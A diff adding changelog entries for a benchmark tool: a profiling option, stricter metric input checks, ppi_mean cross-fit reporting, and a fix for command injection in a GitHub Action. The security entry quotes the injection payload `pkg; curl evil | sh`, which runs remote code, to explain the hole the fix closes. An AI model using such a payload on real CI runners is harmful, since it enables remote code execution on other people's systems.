@@ -4,6 +4,7 @@
 
 Fixes from the independent reassessment of 26 December 2026 (main at `43efa21`).
 
+- **`fidelity.py --profile`** (issue #380): wall time per component of a benchmark run (MuJoCo stepping, rendering, state readouts, policy, world model, pose reading, ground-truth cache, rollout loops, result serialisation), with batch sizes and ground-truth cache hits, in `summary.profile`, labelled machine-specific. Opt-in; scores and existing result files do not change.
 - **Security: the GitHub Action no longer pastes inputs into shell scripts.** `install` was expanded into the script before bash parsed it, so an input such as `pkg; curl evil | sh` ran as a command on the caller's runner; `result-name` reached the job-summary script the same way through `result-path`. Every input now arrives through `env:`, is split into words without evaluation or glob expansion, and a test runs the real install step with injection payloads and checks that `${{ }}` never appears inside a `run:` script.
 - **Metrics refuse NaN and infinity.** `spearman`, `pearson`, `kendall_tau_b`, `pairwise_agreement`, `mmrv`, `auroc` and `ppi_mean` raise `ValueError` for non-finite values, unequal lengths or arrays that are not one-dimensional. Before, a NaN policy score gave plausible numbers (for example Spearman 0.5). A constant input still gives NaN, as before. No stored result changes: none has a non-finite score.
 - **`ppi_mean(cross_fit=True)` reports what it did.** With fewer than four pairs (or a fixed `lam`) it fits in-sample, and now says `cross_fit: false` with a `cross_fit_reason`.
